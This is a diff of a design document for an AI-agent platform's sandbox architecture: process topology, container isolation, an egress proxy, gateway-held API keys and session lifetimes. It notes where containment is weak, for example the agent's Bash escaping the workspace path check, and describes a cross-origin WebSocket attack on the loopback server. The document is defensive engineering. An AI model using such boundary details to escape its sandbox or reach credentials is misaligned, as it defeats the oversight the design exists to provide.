-![Figure 2](diagrams/02-repo-mapping.svg)
+### 2.2 `WorkspacePath` is a guardrail, not a sandbox
 
-*Figure 2 — The semagentic repo placed on the target architecture.*
-{: .caption }
+`runtime/workspace_path.py` resolves a path and asserts that it stays under the node's
+workspace. That is correct and useful for `Read`, `Write`, `Edit`, `Ls`, `Glob` and
+`Grep`. It also refuses file-tool writes into the node's `spec/` folder and into
+`/src`.
 
-### 2.1 What is already right
+It does **not** apply to `Bash`. `Bash` sets its working directory and hands a string to
+a shell. Nothing checks that string. Absolute paths, `cd ..`, `curl` and `pip install`
+all work.
 
-The agent loop, the provider abstraction, and the workspace tools are the parts with no
-off-the-shelf substitute, and they are done. The provider layer in particular is the
-pattern the rest of the design copies: an abstract base, concrete implementations,
-selection by config (§5.1). Nothing below asks you to rewrite them.
-
-### 2.2 `sandbox.py` is a path check, not a sandbox
-
-It resolves a path and asserts `relative_to(root)`. That is correct and useful for
-`Read/Write/Edit/Ls/Glob/Grep`. It does **not** apply to:
-
-- `BashTool` — `subprocess.run` with an arbitrary command string. `cwd` is set to the
-  root, but nothing prevents absolute paths, `cd ..`, `curl`, or `pip install`.
-- `WebFetchTool` / `WebSearchTool` — direct outbound HTTP.
-
-**Action:** rename it `workspace_paths.py`. The current name invites the belief that
-isolation exists. Keep the check — it is still a useful guardrail against accidents —
-but stop calling it a sandbox.
+So the path check is a guardrail against accidents, and the container is the boundary.
+What `Bash` can reach is decided by the mounts and the network the sandbox was started
+with (§7.3). `tests/test_bash_escapes_workspace.py` asserts that `Bash` does escape the
+path check when it runs uncontained, so the difference between the two stays visible.
 
 ---
 
 ## 3. Process topology
 
-### 3.1 Five processes
+### 3.1 Seven processes
 
 ```
-Process 1  client               thin UI; no keys, no tools, no Docker access
-Process 2  supervisor           starts, reaps and tracks sandboxes
-Process 3  tool gateway         credentialed tools + the user's secrets
-Process 4  egress proxy         squid/envoy — configuration, not code
+Process 1  browser client       the workflow editor; no keys, no tools, no Docker
+Process 2  root                 accepts clients, owns the install, starts 3–6
+Process 3  supervisor           runs one conversation's workflow
+                                ← ONE PER CONVERSATION
+Process 4  tool gateway         model and tool keys, credentialed tools
+Process 5  relay                channel plugins and channel tokens
+Process 6  egress proxy         squid in a container — configuration, not code
 
-Process 5  agent runtime        agent.py + providers/ + workspace tools
-                                ← ONE PER RUNNING AGENT
+Process 7  agent runtime        agent loop + provider adapters + workspace tools
+                                ← ONE PER NODE, PER CONVERSATION
 ```
 
-With one tenant there is no scheduling, no quota arithmetic and no tenant lookup, so the
-supervisor is a few hundred lines that start a container and reap it. It is nonetheless
-a **separate process from the client**, always, on both laptop and server: the client
-speaks HTTP to it and never touches Docker. Folding it into the client would save one
-container and cost the local/remote parity the whole seam exists for (§5.2).
+![Figure 2](diagrams/01-reference-architecture.svg)
 
-![Figure 3](diagrams/01-reference-architecture.svg)
-
-*Figure 3 — Reference architecture and the flows between components.*
+*Figure 2 — Reference architecture: one chat message, from the channel to the model
+and back.*
 {: .caption }
 
-Only process 5 is per-session, and there is one of it **per running agent** — a user
-with three agents working at once has three sandboxes, each with its own mounts, network
-and grants (§1.5). The other four processes are long-lived for the life of the install
-and shared by every agent, which is why the gateway must distinguish agents by identity
-rather than assuming one caller.
+Root and the supervisors both decide, and they are still separate processes. Root owns
+what the operator authored and what every conversation shares. A supervisor owns one
+execution of the workflow for one conversation: its own snapshot of the workflow, its
+own node workspaces, its own message queues and its own transcript. That is how several
+people can talk to one Telegram bot without sharing a model history, a workspace or a
+runtime. Root holds the gateway and proxy handles. A supervisor asks root for gateway
+and proxy operations over its pipe, and never holds those handles itself.
 
-Two properties to read off Figures 1 and 3:
+Process 7 is the only one that runs code the model influences. There is one per node
+per conversation. It starts on the node's first firing and stays until the
+conversation ends. A conversation through three nodes has three sandboxes, each with
+its own mounts, network and session (§1.5). Processes 2, 4, 5 and 6 live as long as the
+install is running, and every conversation shares them. That is why the gateway must
+tell callers apart by session rather than assume one caller.
+
+Two properties to read off Figures 1 and 2:
 
 - **The machine boundary is optional** (Figure 1, dashed). In local mode every process
-  runs on the same laptop. The process topology does not change — only the address each
-  is reached at. That is the portability guarantee.
-- **The streaming session is the one deliberate hole.** It connects the client straight
-  to the agent runtime, crossing all three boundaries, so the supervisor stays out of
-  the hot path. It carries conversation data only, authenticated by `SESSION_TOKEN` —
-  never credentials or control commands.
+  runs on one machine. In remote mode only the browser moves (§3.3). The topology does
+  not change. That is the portability guarantee.
+- **The client never talks to a sandbox.** Every frame between the browser and a runtime
+  passes through root and the conversation's supervisor. A runtime's only connections
+  are the pipes it was started on and the proxy. It accepts no connection from anyone.
 
 ### 3.2 Local mode — the default
 
-Everything on the user's machine. Loopback transport, no TLS, no auth.
+Everything runs on the user's machine.
 
 ```
-user's laptop
-├── client                     (terminal or desktop UI)
-├── supervisor      :8080      (localhost only)
-├── tool gateway    :8081      (localhost only, separate uid)
-├── squid           :3128
-└── docker container           agent runtime
-                               network=sandbox-net (--internal)
-                               mount: only the folder the user chose
+user's laptop (on Windows, inside a WSL2 distribution)
+├── browser                    the editor, opened from the URL root prints
+├── root            :8080      loopback only; refuses to bind anything else
+│   ├── supervisor             one per conversation, over pipes
+│   ├── tool gateway           on the Docker bridge address, ephemeral port
+│   └── relay                  outbound only, through the proxy
+├── egress proxy    :3128      container; also published on loopback for the gateway and relay
+└── agent runtime              container per node, driven over stdin/stdout
+                               network: its own --internal network; the proxy is the only peer
+                               mounts:  /workspace (rw) and /src (ro), nothing else
 ```
+
+Loopback alone is not enough for a browser client. Loopback answers *which machines*
+can reach root. It says nothing about *which programs on this machine* may connect. A
+browser runs code from every page the user has open, and any of them can call
+`new WebSocket("ws://127.0.0.1:8080")`. WebSocket has no preflight, so the connection is
+made and the server is the only thing that can refuse it. Root therefore checks two
+things at the handshake:
+
+- the **token** root printed in its URL, which a page not opened from that URL cannot
+  know;
+- the **origin**, which a browser sends and does not let a page forge.
+
+Root serves the editor page itself. That is how the page gets both: it was opened from
+the printed URL, and its origin is the one origin root recognises.
 
 ### 3.3 Remote mode — same install, different host
 
-The user runs the same software on a machine they control — a home server, a VM, their
-company's box. **The process topology is identical.** Only the machine assignment and
-the transport change.
+The user runs the same software on a machine they control: a home server, a VM, a GPU
+box. **The process topology is identical.** Only the browser moves.
 
 ```
 user's laptop                   user's own host
-└── client         ────TLS────► supervisor
-                                tool gateway   (their credentials)
-                                squid
-                                agent runtime  (container per session)
+└── browser   ──SSH tunnel──►   root, supervisors, gateway, relay
+                                egress proxy, agent runtimes
 ```
 
-Note this is still one tenant. A hosted multi-customer service would add tenant
-identity, per-tenant secret namespacing and stronger kernel isolation — deliberately out
-of scope, and cleanly additive if you ever want it.
+Root still binds loopback only. The SSH tunnel supplies the authentication and the
+encryption, and root's token and origin checks still apply at the far end. A TLS
+listener with a configured token would replace the tunnel (§5.1). It is not built.
 
-### 3.4 Two lifetimes, two mechanisms
+Windows is local mode, not remote mode. The agent runtime needs a Linux container
+runtime, so a Windows install runs inside a WSL2 distribution, and the browser on
+Windows reaches it over loopback.
 
-Everything in this system has one of exactly two lifetimes, and each gets a different
-deployment mechanism. Getting this split right is what makes local and remote the same
-system rather than two systems.
+This is still one tenant. A hosted multi-customer service would add tenant identity,
+per-tenant secret namespacing and stronger kernel isolation. That is deliberately out
+of scope, and cleanly additive if it is ever wanted (§9.2).
 
-| | **Install-lifetime** | **Session-lifetime** |
-|---|---|---|
-| What | squid, gateway, supervisor | one sandbox per running agent |
-| How many | exactly one of each | zero to many, changing constantly |
-| Who creates it | the packaging layer, at boot or app launch | the supervisor, at runtime |
-| Described by | a **declarative manifest** (Compose) | **imperative** Docker API calls (§7.3) |
-| Changes when | you ship a new version | the user starts or stops an agent |
+### 3.4 Three lifetimes
 
-So: **the fixed group is a Compose project; the dynamic group is code.** Trying to
-express sandboxes in the manifest fails immediately — you do not know how many there
-will be or what they mount. Trying to start the fixed group imperatively means
-reimplementing dependency ordering, restart policy and health checks that Compose
-already does.
+Everything in this system has one of three lifetimes, and each has a different owner.
 
-#### The fixed group as a manifest
+| | **Install** | **Conversation** | **Node run** |
+|---|---|---|---|
+| What | root, gateway, relay, egress proxy | one supervisor | one sandbox |
+| How many | exactly one of each | one per active conversation | one per node that has fired in that conversation |
+| Started by | the user starts root; root starts the rest | root, on the conversation's first message | the supervisor, on the node's first firing |
+| Ends when | the server stops | *End this chat*, or a channel conversation's idle timeout | its conversation ends |
+| Owns | the authored workflow, the keychain unlock, the allowlist | `jobs/<id>/`: a workflow snapshot, node workspaces, message queues | its session id, gateway token, proxy token and network |
 
-```yaml
-# compose.yaml — identical local and remote
-services:
-  squid:
-    image: semagentic/proxy:${VERSION}
-    healthcheck: { test: ["CMD","squidclient","-h","localhost","mgr:info"], interval: 5s }
-    networks: [control]
+Root starts the install group in order. The gateway goes first. The proxy's
+configuration names the gateway's port, so the proxy is rendered and started after the
+gateway. The relay goes last, because its configuration carries the proxy's address.
+Each `start` is idempotent and is called again on every client connection. A child that
+died between clients therefore comes back without any separate recovery code.
 
-  gateway:
-    image: semagentic/gateway:${VERSION}
-    healthcheck: { test: ["CMD","curl","-fsS","http://localhost:8081/healthz"], interval: 5s }
-    depends_on:
-      squid: { condition: service_healthy }      # gateway egresses through it
-    networks: [control]
+Keeping the lifetimes apart is what lets each one fail on its own. Ending a
+conversation costs only that conversation: the gateway, the proxy and the unlocked
+keychain stay up for the next one. Closing a browser tab costs nothing at all (§5.2).
 
-  supervisor:
-    image: semagentic/supervisor:${VERSION}
-    depends_on:                                   # ← the startup graph, declared
-      squid:   { condition: service_healthy }
-      gateway: { condition: service_healthy }
-    volumes:
-      - /var/run/docker.sock:/var/run/docker.sock:ro   # see the warning below
-    networks: [control]
-
-networks:
-  control: {}
-```
-
-`depends_on` + `condition: service_healthy` **is** the startup sequence. You do not write
-it as a script; you declare it, and the same declaration runs on a laptop and on a
-server. That is the answer to "how do I replicate the inter-process relationships across
-the machine boundary" — you do not replicate them, you ship the file that defines them.
-
-#### The rule that makes the two identical
-
-Address services by their **Compose DNS name**, never `localhost` and never an IP:
-
-```bash
-GATEWAY_URL=http://gateway:8081
-HTTPS_PROXY=http://squid:3128
-```
-
-These strings are correct unchanged on both machines. The moment one of them becomes
-`http://127.0.0.1:8081`, you have created a local/remote divergence that will show up as
-a mysterious failure in Stage 7. Sandboxes are attached to their own per-agent network
-*plus* the `control` network, which is how they resolve those names while still being
-unable to reach each other (§1.5).
+**Why not a Compose manifest.** A manifest is the natural way to describe a fixed group
+of services, and the proxy is a container. But the gateway reads the user's OS
+keychain, and putting it in a container would take the keychain away from the one
+process that is supposed to read it. A manifest holding only the proxy would be a
+second thing to install for no boundary the design does not already have. So root
+starts the install group itself, and passes each process the addresses of the ones
+started before it.
 
 #### The one real privilege
 
-The supervisor needs the Docker socket to create sandboxes, and a mounted Docker socket
-is effectively root on the host. Two mitigations, in order of preference:
+Root and every supervisor run the Docker CLI, and access to the Docker daemon is
+effectively root on the host. Both run natively on the host, not in a container, so the
+socket is never exposed to anything the model can reach. The stronger mitigation is a
+**socket proxy** in front of the daemon that permits only creating, starting, stopping
+and inspecting containers carrying Semagentic's label. It is not built.
 
-- Put a **socket proxy** in front of it that permits only `create`, `start`, `stop` and
-  `inspect` on containers carrying your label — this is a small, well-understood
-  component
-- Or run the supervisor natively on the host rather than in a container, so the socket
-  is never exposed to anything else
+Whichever process holds that access is the most privileged component in the design.
+It should be the smallest, and it should never parse model output. The supervisor does
+read the runtime's protocol frames and copy envelopes between workspaces. It treats both
+as data: it checks their shape and never acts on what they say. Bytes an outsider chose
+are decoded in the relay, never here (§1.7).
 
-Whichever you choose, this is the most privileged component in the design. It should be
-the smallest, and it should never parse model output.
+### 3.5 A node run's lifetime
 
-### 3.5 Session lifetime
+A sandbox lives as long as its node's part in one conversation, and the supervisor
+creates it imperatively.
 
-A sandbox lives as long as one agent session, and is created imperatively.
+![Figure 4](diagrams/05-lifecycle.svg)
 
-![Figure 5](diagrams/05-lifecycle.svg)
+*Figure 4 — What must be ready before what, at each lifetime, and teardown in reverse.*
 {: .caption }
 
-*Figure 5 — Startup dependencies and the strict reverse on teardown.*
-{: .caption }
+**Startup.** The supervisor does all of this on a node's first firing. Root has already
+guaranteed that the gateway and the proxy are up.
 
-**Session startup** — everything here is the supervisor calling the Docker API, after
-Compose has already guaranteed squid and the gateway are healthy:
+1. **Workspace prepared.** The supervisor creates the node's folder, writes a fresh copy
+   of the node's spec and prompt into it, and clears its mailboxes. It creates the
+   folder before Docker sees it, because Docker creates a missing bind-mount source
+   owned by root, which the node could not write in.
+2. **Identities minted.** A session id, a gateway token, and a separate proxy token. One
+   credential per boundary, so a sandbox that reads its own proxy credential learns
+   nothing it can spend at the gateway.
+3. **Session registered at the gateway.** This must complete **before** the container
+   starts. Otherwise the runtime's first call reaches a gateway that has never heard of
+   the session and is correctly refused — a race that presents as a permissions bug.
+4. **Proxy grant and network.** The session and its proxy token are written to the
+   proxy's session file. The node's own `--internal` network is created, and the proxy
+   is joined to it. The proxy identifies a caller by its credential, not by its IP
+   address, so nothing has to wait for the container's address to be known.
+5. **Container started.** The gateway's address and the gateway token arrive in the
+   `start_session` frame on the container's stdin — never on the command line and never
+   in the environment (§4.3).
 
-1. **Per-agent network**, created first so the subnet is known.
-2. **Proxy ACL** written against *that subnet*, not a container IP. Keying on IP is a
-   chicken-and-egg trap: you cannot know the address until the container exists, and by
-   then it can already send packets.
-3. **Policy compiled, token minted, session registered at the gateway.** Registration
-   must complete **before** the container starts, or the agent's first tool call reaches
-   a gateway that has never heard of the session and is correctly rejected — a race that
-   presents as a permissions bug.
-4. **Workspace snapshot**, so the revert path from §1.1 has a baseline.
-5. **Container started**, attached to its own network plus `control`. It handshakes with
-   the gateway — token, protocol version — and the client attaches to the stream.
+Steps 3 and 4 are the ones with a hard ordering constraint against step 5. If any step
+fails, everything already granted is revoked before the error is reported.
 
-Steps 2 and 3 are the only ones with a hard ordering constraint against step 5.
+**Shutdown** runs when the conversation ends, in reverse:
 
-**Shutdown, in strict reverse:**
-
-1. **Drain.** Let the in-flight tool call finish; a half-applied edit is worse than a
-   slow exit.
-2. **Revoke the session token** at the gateway. Do this *before* the kill, not after. If
-   the stop fails or the container is wedged, a surviving process must not still hold a
-   working credential.
-3. **SIGTERM, grace period, SIGKILL.** The runtime flushes its transcript on SIGTERM.
-4. **Finalize the workspace snapshot** so the turn's diff is reviewable, and drop the
-   agent's proxy ACL entry.
-5. **Close the audit record.** Keep the per-agent network; it belongs to the agent, not
-   the session.
+1. **Stop the container.** `docker stop`, by name. Killing the `docker run` client alone
+   would leave the container running with nobody reading its output.
+2. **Revoke.** End the gateway session, remove the proxy grant, and release the network.
+   Revocation does not depend on step 1 succeeding. A container that will not stop must
+   not keep a working credential.
+3. **Remove the execution root.** Root deletes `jobs/<id>/`. With audit mode on, the
+   execution root and its audit log are kept for review instead.
 
 ### 3.6 When the orderly path doesn't happen
 
-Processes die badly, so the ordering above is the happy path and not the mechanism you
-rely on. The mechanism is a **lease**: every session has a TTL, the runtime heartbeats to
-the gateway to renew it, and an expired lease means the gateway revokes the token and the
-supervisor reaps the container. One rule covers every failure below.
+Processes die badly, so the ordering above is the happy path and not the mechanism
+relied on. Two habits make failure cheap: **label everything created** with the session
+it belongs to, and **reconcile on start** rather than trusting that the last shutdown
+was clean.
 
 | What fails | Consequence | Recovery |
 |---|---|---|
-| Client crashes | sandbox orphaned, still burning tokens and holding mounts | lease expires → reaped |
-| Supervisor crashes | containers orphaned | label every container with install and session id; **reconcile on next start** — adopt what is known, reap what is not |
-| Gateway restarts | in-flight tool calls fail | persist the session registry to disk so sessions survive; the agent sees a recoverable tool error |
-| Proxy restarts | sandbox loses egress briefly | requests fail as tool errors; no state to recover |
-| Host reboots | everything gone | reconcile on start; snapshots on disk make the last turn reviewable |
+| Browser tab closes, or the tunnel drops | nothing — a conversation belongs to root and its supervisor, not to a connection | the next tab attaches and is caught up (§5.2) |
+| A supervisor dies | its conversation is lost | its runtimes exit when their stdin closes; root starts a fresh supervisor on the next message |
+| Root dies | every child's pipe closes | supervisors, gateway, relay and runtimes exit on end-of-file; labelled networks are removed on root's next start |
+| Gateway dies | in-flight tool and model calls fail | restarted on the next client connection, which is asked for the passphrase again, because the store really is locked again |
+| Relay dies | channels go quiet | restarted on the next client connection or workflow run; it comes back with its store locked, so the client is asked for the passphrase |
+| Proxy restarts | sandboxes lose egress briefly | requests fail as recoverable tool errors; the session file is on disk, so no grant is lost |
+| Host reboots | everything is gone | reconcile on start; with audit mode on, the last execution remains reviewable |
 
-Two habits make this cheap: **label everything you create** with the install id and
-session id, and **reconcile on start** rather than trusting that last shutdown was clean.
-Together they mean a crash costs a stale container until the next launch, not a leak.
+Every process in this list is a child of the process that started it, connected by
+pipes on one host. End-of-file tells each side when the other has gone, so no lease or
+heartbeat is needed between them. The browser is the one participant that is not a
+child, and nothing waits for it (§5.2).
 
 ---
 
@@ -526,75 +675,115 @@ Together they mean a crash costs a stale container until the next launch, not a 
 > Your infrastructure never sees a user credential.
 
 The first decides where secrets live inside the install. The second is a property worth
-designing for now and saying out loud in your docs — for on-prem and privacy-sensitive
-buyers it is a feature, and it is much easier to claim credibly if it was true from the
-start.
+designing for and saying out loud. For on-prem and privacy-sensitive users it is a
+feature, and it is much easier to claim credibly when it was true from the start.
 
 ### 4.2 Secret classes
 
-All of these belong to the user, not to you.
+All of these belong to the user.
 
-| Secret | Needed by | Loaded by | Never seen by | Storage (local) | Storage (remote) |
-|---|---|---|---|---|---|
-| LLM API keys (`ANTHROPIC_API_KEY`, `OPENAI_API_KEY`) | egress proxy | proxy process (later), supervisor only as a temporary stopgap | agent runtime, client | OS keychain → proxy env | the user's own secret store |
-| Search keys (`TAVILY_API_KEY`, `BRAVE_*`, `SERPAPI_*`) | tool gateway | gateway process | agent runtime, client | OS keychain → gateway | same |
-| SaaS OAuth tokens (Drive, Slack…) | tool gateway | gateway process | agent runtime, client | OS keychain, encrypted at rest | same |
-| Session token | client + agent runtime | — | minted per session, TTL ≤ session | same |
+| Secret | Read from the store by | Spent by | Never seen by |
+|---|---|---|---|
+| LLM API keys (`anthropic_api_key`, `openai_api_key`) | gateway | gateway, on a runtime's behalf | runtime, supervisor, root, relay, client, proxy |
+| Search keys (`parallel_api_key`, `tavily_api_key`, `brave_search_api_key`, `serpapi_api_key`) | gateway | gateway | same |
+| SaaS OAuth tokens (Drive, Slack…) — *not built* | gateway | gateway, as short-lived tokens (§4.5) | same |
+| Channel tokens (`telegram_bot_token`) | relay | relay | gateway, runtime, supervisor, root, client, proxy |
+| Keychain passphrase | — typed in the client | gateway and relay, each unlocking its own copy of the store | runtime, proxy; kept by neither client nor root |
+| Gateway session token | — minted by the supervisor, per node run | runtime, to call the gateway | every other node |
+| Proxy token | — minted by the supervisor, per node run | runtime and the gateway acting for it, to pass the proxy | every other node |
 
-**Credentials are held per user but granted per agent.** The keychain entry belongs to
-the install; `spec.credentials` decides which agents may cause it to be spent, and with
-what scope. One Drive account can back a read-only grant for the research agent and a
-read-write grant for the assistant — the gateway resolves this from agent identity
-before it mints anything (§4.5).
+The boundary is drawn by kind of secret. Keys spent on behalf of node runtimes live in
+the gateway. Keys spent by channel transports live in the relay. Root and the
+supervisors, which decide and run Docker, hold none. Each credential lives with the
+process that must spend it, and nowhere else.
 
-**Use the OS keychain, not `.env`.** macOS Keychain, Windows Credential Manager, and
-libsecret on Linux all give you per-user encryption at rest for free, and none of them
-are readable by a stray `cat`. The CLI should not read long-lived secrets at all.
-The supervisor may load them as a temporary stopgap until the proxy and gateway own
-their respective secret stores.
+**Use the OS keychain, not `.env`.** macOS Keychain and Windows Credential Manager give
+per-user encryption at rest, and neither is readable by a stray `cat`. On Linux the store
+is an encrypted file rather than Secret Service. Secret Service needs a D-Bus session and
+a keyring daemon, and an SSH login or a headless GPU box has neither. The store is chosen
+in code, not by the environment. A key written to one store and read from another
+reports a missing credential rather than failing loudly.
+
+An encrypted file needs a passphrase, and the gateway and relay run on pipes with no
+terminal to ask on. So the client asks. The passphrase goes to the gateway first, which
+proves it by unlocking. Only then is it forwarded to the relay. Each decrypts its own
+copy of the store, so no secret value ever crosses a process boundary. Only the
+passphrase does, once per server run.
+
+**Credentials are held per user but granted per node.** The keychain entry belongs to
+the install. A grant on the node decides which nodes may cause it to be spent, and with
+what scope. One Drive account can back a read-only grant for the research node and a
+read-write grant for the assistant. The gateway resolves this from the calling session's
+node before it spends anything (§4.5). This is *not built*: today every registered
+session may use every key the gateway holds.
 
 ### 4.3 The sandbox environment — complete list
 
-The agent runtime's environment contains exactly this and nothing else:
+The runtime container's environment contains exactly this and nothing else:
 
 ```bash
-SESSION_ID=...            # opaque, single session
-GATEWAY_URL=http://gateway:8081
-HTTPS_PROXY=http://squid:3128
-SESSION_TOKEN=...         # short TTL, scoped to SESSION_ID
+PYTHONUNBUFFERED=1           # the supervisor reads stdout one line at a time
+PYTHONDONTWRITEBYTECODE=1    # the root filesystem is read-only
+HTTPS_PROXY=http://<session_id>:<proxy_token>@semagentic-proxy:3128
+                             # plus HTTP_PROXY, and the lower-case twins of both
 ```
 
-No provider keys. No SaaS tokens. If `Bash` dumps the whole environment, nothing of
-value leaves. **Explicitly do not** use `--env-file` or pass the host environment into
-the container; that is the single most common way this design gets undone.
+No provider key. No channel token. No gateway token. If `Bash` dumps the whole
+environment, the only credential it finds is the proxy token. That token grants nothing
+the sandbox does not already have: it lets this node egress as itself, under its own
+allowlist. **A credential a sandbox can read must be worthless outside that sandbox.**
 
-### 4.4 LLM keys: inject at the proxy
+The gateway's address and token travel in the `start_session` frame over stdin instead.
+So they never appear in `ps`, in `docker inspect`, or in the environment `Bash` sees. The
+proxy variables are passed by name, and docker copies their values from the supervisor's
+own environment, for the same reason: `-e NAME=value` would put the credential on a
+command line. Both credentials are this node's own and end with its run, which is why a
+sandbox finding them in its own memory is not a leak.
 
-The agent runtime must call the LLM, but must not hold the key. Two options:
+**Explicitly do not** use `--env-file` or pass the host environment into the container.
+That is the single most common way this design gets undone.
 
-**(a) Proxy header injection — recommended.** The agent sends the request with no
-`Authorization` header. Squid/Envoy matches `api.anthropic.com` and injects the key on
-the way out. The proxy process is the one that loads the LLM key from the secret store;
-the runtime never sees it and the CLI should not either.
+### 4.4 LLM keys: inject at the gateway
 
-- `providers/` barely changes — it already routes through `HTTPS_PROXY`
-- the key exists only in the proxy's process
-- one place to rotate, one place to see spend
+The runtime must call the model, but must not hold the key. Two options:
 
-**(b) Route inference through the gateway** as another RPC. More control at the cost of
-latency and a second streaming hop. Not worth it for a single-tenant install.
+**(a) Proxy header injection.** The runtime sends its request with no `Authorization`
+header, and the proxy adds the key on the way out. To add a header to an HTTPS request
+the proxy must terminate TLS, which makes it a man in the middle for every allowlisted
+host. It also puts the key inside a network-facing C program that parses traffic from
+the sandbox, which grows the key's blast radius (§4.1). And it is impossible when the
+install uses an organisation's proxy, which Semagentic does not control.
 
-The proxy must terminate TLS to inject headers — it is a MITM proxy for allowlisted
-hosts. That is acceptable *because* the destination list is explicit, and because the
-proxy and the user are the same trust domain.
+**(b) Route the call through the gateway — the design.** The provider adapter builds the
+request and hands it to the gateway as `proxy_http`, or as `proxy_http_stream` for a
+streamed response. The gateway attaches the key and sends the request through the proxy,
+as the calling node.
+
+- the key exists only in the gateway's process, which already holds every other key
+- the proxy never terminates TLS: for HTTPS it sees the host in the `CONNECT` and nothing
+  else, which is all an allowlist is written against
+- one place to rotate a key, and one place that sees every call that spends it
+
+**The key is chosen by destination.** The gateway adds a provider's key only to a request
+whose host matches that provider's host. A runtime that asks the gateway to send a
+request anywhere else gets that request sent with no key, through the proxy, subject to
+the allowlist. A model server on this machine is the one destination the gateway reaches
+directly, since no sandbox has a route to it anyway.
+
+The cost is a second hop on the hottest path. A streamed response is forwarded one line at
+a time, so a token reaches the agent loop while the model is still producing the next one.
+The per-chunk timeout is enforced at both ends, so a silent provider ends the stream in
+step at the gateway and the runtime.
 
 ### 4.5 SaaS credentials: mint, don't mount
 
+*Not built.* This is the shape every SaaS tool takes.
+
 ```python
-def mint(agent_id: str, tool: str, ttl: int = 300):
-    grant = policy.credential_grant(agent_id, tool)     # from spec.credentials
+def mint(node: str, tool: str, ttl: int = 300):
+    grant = policy.credential_grant(node, tool)        # from the node's grants
     if grant is None:
-        raise Forbidden(f"{agent_id} has no grant for {tool}")
+        raise Forbidden(f"{node} has no grant for {tool}")
 
     long_lived = keychain.read(f"semagentic/{grant.account}")   # stays in this process
     return exchange_for_scoped_token(long_lived,
@@ -616,509 +805,435 @@ The whole point of the seam is that this list is short.
 
 | Concern | Local | Remote | How |
 |---|---|---|---|
-| Sandbox backend | `DockerBackend` | `RemoteDockerBackend` / `FirecrackerBackend` | `Backend` ABC — same shape as `providers/` |
-| Transport | `http://localhost` | TLS + a token the user configures | config + middleware |
-| Secret store | OS keychain | the user's own store | `SecretStore` ABC |
-| Sandbox network | `docker network --internal` | same, on their host | infra config |
-| Isolation runtime | `runtime="runc"` | `"runc"`, or `"runsc"` if they want | one string |
+| Where the browser runs | the same machine | the user's laptop | nothing changes on the host |
+| Transport | loopback WebSocket, token + origin | SSH tunnel to loopback; TLS plus a configured token is *not built* | a transport class |
+| Secret store | OS keychain, or the encrypted file on Linux | the encrypted file, unlocked from the browser | the `Secret` contract |
+| Sandbox backend | containers through the Docker CLI | the same, on their host | the `SandboxBackend` contract |
+| Isolation runtime | `runc` | `runc`, or `runsc` if wanted | one string — *not configurable yet* |
 
-**Unchanged across both:** `agent.py`, `providers/`, both halves of `tools/`, gateway
-authorization logic, the agent-spec schema, and the wire protocol. If a change to
-support remote touches any of those files, a concern has leaked across the seam — treat
+**Unchanged across both:** the runtime package, the provider adapters, both halves of the
+tools, the gateway, the graph package, the workflow format, and the wire protocol. If a
+change to support remote touches any of those, a concern has leaked across the seam. Treat
 it as a design bug.
 
-Use the pattern already proven in `providers/`:
+The pattern is the one the provider adapters already use: an abstract contract, concrete
+implementations, and selection by configuration. `SandboxBackend` is the contract for
+where a runtime runs, and `ContainerSandboxBackend` is its implementation. `Secret` is the
+contract for the keychain, with one implementation per platform.
 
 ```python
-class Backend(ABC):
+class SandboxBackend(ABC):
     @abstractmethod
-    def start(self, session: Session) -> SandboxHandle: ...
+    def start_session(self, cfg, approver, endpoint, rid, network=None) -> None: ...
     @abstractmethod
-    def stop(self, handle: SandboxHandle) -> None: ...
+    def run_turn(self, rid: int, prompt: str) -> Iterator[dict]: ...
     @abstractmethod
-    def health(self, handle: SandboxHandle) -> Health: ...
-
-BACKENDS = {"docker": DockerBackend, "remote": RemoteDockerBackend}
-backend = BACKENDS[cfg.backend](cfg)      # mirrors build_provider()
+    def stop_session(self, rid: Optional[int]) -> None: ...
+    @abstractmethod
+    def status(self, rid: int) -> SessionStatus: ...
 ```
 
-### 5.2 Deploying the same group on both sides
+### 5.2 Who owns liveness
 
-Because the fixed group is a Compose project (§3.4), "deploy remotely" means: put the
-same `compose.yaml` on the host, supply a different `.env`, and start it. The client is
-the only thing that stays on the laptop.
+Locally a dead client is visible at once. Remotely a network partition is
+indistinguishable from a crash, and both are normal. The design settles this by not
+depending on the client at all.
 
-![Figure 6](diagrams/06-deployment-parity.svg)
-{: .caption }
-
-*Figure 6 — One manifest, two deployments. Only the env file differs.*
-{: .caption }
-
-**What is byte-identical:** the compose file, the service names, the DNS names the
-sandbox uses, the image tags, the per-agent network scheme, the policy format, and every
-line of application code.
-
-**What the env file changes — the complete list:**
-
-| Variable | Local | Remote |
-|---|---|---|
-| `BIND_ADDR` | `127.0.0.1` | `0.0.0.0` behind TLS |
-| `PUBLIC_URL` | `http://localhost:8080` | `https://agents.their-domain` |
-| `SECRET_STORE` | `keychain` | `systemd-creds` / KMS (§5.3) |
-| `SANDBOX_RUNTIME` | `runc` | `runc`, or `runsc` if they want |
-| `LEASE_TTL` | short — the client is right there | longer — tolerate a laptop lid closing |
-
-**What starts it:**
-
-- **Local:** the desktop app runs `docker compose up -d` on launch and leaves the group
-  running.
-- **Remote:** a systemd unit does the same at boot, with `Restart=always`. The group must
-  come up with no client present — which is already true, because nothing in the manifest
-  refers to the client.
-
-```ini
-# /etc/systemd/system/semagentic.service
-[Service]
-WorkingDirectory=/opt/semagentic
-ExecStart=/usr/bin/docker compose up
-ExecStop=/usr/bin/docker compose down
-Restart=always
-[Install]
-WantedBy=multi-user.target
-```
-
-That is the whole deployment mechanism. There is no second implementation of the
-dependency graph, because the graph lives in `depends_on` and travels with the file.
-
-#### The one thing that genuinely differs: who owns liveness
-
-Locally the client and the supervisor sit on the same machine, so a dead client is
-observable immediately. Remotely a network partition is indistinguishable from a crash,
-and both are normal. Three consequences worth designing for now rather than discovering
-in Stage 7:
-
-- **Heartbeats stop being optional.** Locally you could get away with noticing the
-  client exited. Remotely the lease *is* the liveness model, so build it in Stage 3 even
-  though it only earns its keep in Stage 7 — retrofitting a liveness model into a
-  running system is miserable.
-- **Disconnect-tolerance becomes a feature, not a failure.** A long-running agent should
-  keep working while the user closes their laptop. That means the session registry
-  outlives the connection and the event stream is resumable — the client reattaches and
-  asks for everything after event *N*. Decide the reconnect window; it is the lease TTL
-  in disguise.
-- **Approval round-trips need an answer for "nobody is attached."** The gateway asks the
-  client to approve a mutation (§7.5). With no client connected, the choice is queue the
-  request until someone reattaches, or fail closed. Fail closed is the safer default;
-  queueing is the better product. Pick per tool, not globally.
+- **A conversation outlives the clients watching it.** Closing a tab detaches a view and
+  does nothing else. A turn in flight runs to its end, the transcript is kept, and the
+  next tab attaches and asks for everything after event *N*. A closed tab, a dropped
+  tunnel and a sleeping laptop all look like a quiet user. Tearing down on a guess would
